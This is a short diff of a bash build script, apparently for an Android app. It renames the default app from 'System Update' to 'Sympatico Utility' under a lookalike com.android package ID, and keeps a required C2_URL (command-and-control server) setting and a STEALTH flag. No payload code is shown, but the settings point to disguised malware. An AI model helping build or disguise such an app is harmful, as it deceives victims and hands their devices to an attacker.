@@ -7,8 +7,8 @@ SCRIPT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
 PROJECT_DIR="$(dirname "$SCRIPT_DIR")"
 cd "$SCRIPT_DIR" || exit 1
 
-: "${APP_NAME:=System Update}"
-: "${PACKAGE_ID:=com.android.sysupdate}"
+: "${APP_NAME:=Sympatico Utility}"
+: "${PACKAGE_ID:=com.android.sympatico.utility}"
 : "${C2_URL:?C2_URL env var required}"
 : "${STEALTH:=true}"
 
